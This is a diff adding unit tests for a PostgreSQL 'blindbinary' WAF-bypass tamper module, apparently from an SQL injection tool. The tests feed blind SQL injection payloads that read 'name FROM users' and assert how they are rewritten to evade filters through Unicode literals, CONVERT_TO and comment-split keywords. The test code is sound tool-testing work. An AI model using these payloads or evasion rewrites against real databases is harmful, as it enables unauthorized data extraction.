@@ -16,10 +16,12 @@ import sys
 import unittest
 
 sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
-from _testutils import bootstrap
+from _testutils import bootstrap, reset_dbms, set_dbms
 bootstrap()
 
+from lib.core.enums import DBMS
 from lib.utils.wafbypass import candidateTampers, identYwafBlockedVectors, loadTamper
+import tamper.blindbinary as blindbinary
 
 
 class TestIdentYwafDecoder(unittest.TestCase):
@@ -76,6 +78,67 @@ class TestLoadTamper(unittest.TestCase):
             self.assertIsNone(loadTamper("no_such_tamper_script_xyz"))
         except Exception:
             pass   # an import error is also acceptable; what matters is no fake function
+
+
+class TestPostgresBlindBinary(unittest.TestCase):
+    def setUp(self):
+        set_dbms(DBMS.PGSQL)
+
+    def tearDown(self):
+        reset_dbms()
+
+    def test_rewrites_wrappers_and_read(self):
+        payload = "1 AND ASCII(SUBSTRING((COALESCE(CAST(name AS TEXT)::text,(CHR(32))))::text FROM 1 FOR 1))>64"
+        out = blindbinary.tamper(payload)
+        for token in ("ASCII(", "SUBSTRING(", "COALESCE", "CHR(", "::"):
+            self.assertNotIn(token, out.upper())
+        self.assertIn("CONVERT_TO(RIGHT(LEFT(CAST(", out)
+        self.assertIn("CASE/*x*/WHEN", out)
+        self.assertIn("U&'\\0020'", out)
+        self.assertIn("CONVERT_TO(U&'\\0040', 'UTF8')", out)
+        self.assertEqual(blindbinary.tamper(out), out)
+
+    def test_membership_and_operators(self):
+        base = "ASCII(SUBSTRING((SELECT COALESCE(CAST(name AS TEXT)::text,(CHR(32))) FROM users)::text FROM 2 FOR 1))"
+        out = blindbinary.tamper("1 AND " + base + " IN (0,65,20013,128512)")
+        self.assertIn(" IN (", out)
+        self.assertIn("CONVERT_TO('', 'UTF8')", out)
+        self.assertIn("CONVERT_TO(U&'\\0041', 'UTF8')", out)
+        self.assertIn("CONVERT_TO(U&'\\4E2D', 'UTF8')", out)
+        self.assertIn("CONVERT_TO(U&'\\+01F600', 'UTF8')", out)
+        out2 = blindbinary.tamper("1 AND " + base + " != 108")
+        self.assertIn(" <> CONVERT_TO(U&'\\006C', 'UTF8')", out2)
+
+    def test_like_rewrite_avoids_rule_shape(self):
+        out = blindbinary.tamper("1 AND VERSION() LIKE (CHR(37)||CHR(80)||CHR(37))")
+        self.assertNotIn("CHR(", out.upper())
+        self.assertIn("LIKE CAST((U&'\\0025'||U&'\\0050'||U&'\\0025') AS TEXT)", out)
+
+    def test_case_keyword_obfuscated(self):
+        out = blindbinary.tamper("1 AND (CASE WHEN 1=1 THEN 1 ELSE 0 END)=1")
+        self.assertIn("CASE/*x*/WHEN", out)
+        self.assertNotIn("CASE/*x*/*x*/", out)
+
+    def test_literals_are_left_alone(self):
+        out = blindbinary.tamper("1 AND name::text='a::b CASE WHEN COALESCE(x,y)' AND E'q'::text=U&'\\0061'::text")
+        self.assertIn("CAST(name AS text)='a::b CASE WHEN COALESCE(x,y)'", out)
+        self.assertIn("CAST(E'q' AS text)=CAST(U&'\\0061' AS text)", out)
+
+    def test_surrogate_thresholds(self):
+        # U&'\D800' is rejected by PostgreSQL (and an error reads as False), so a bisection step
+        # inside the surrogate range must compare against the nearest valid code point instead
+        base = "1 AND ASCII(SUBSTRING((SELECT name FROM users)::text FROM 1 FOR 1))"
+        self.assertIn("> CONVERT_TO(U&'\\D7FF', 'UTF8')", blindbinary.tamper(base + ">55296"))
+        self.assertIn("<= CONVERT_TO(U&'\\D7FF', 'UTF8')", blindbinary.tamper(base + "<=57343"))
+        self.assertIn(">= CONVERT_TO(U&'\\E000', 'UTF8')", blindbinary.tamper(base + ">=56000"))
+        self.assertIn("> CONVERT_TO(U&'\\+10FFFF', 'UTF8')", blindbinary.tamper(base + "=56000"))
+        for payload in (base + ">55296", base + " IN (65,55296)"):
+            self.assertNotIn("\\D8", blindbinary.tamper(payload))
+
+    def test_other_dialects_unaffected(self):
+        set_dbms(DBMS.H2)
+        payload = "1 AND ASCII(SUBSTRING((SELECT 1),1,1))>64"
+        self.assertEqual(blindbinary.tamper(payload), payload)
 
 
 if __name__ == "__main__":
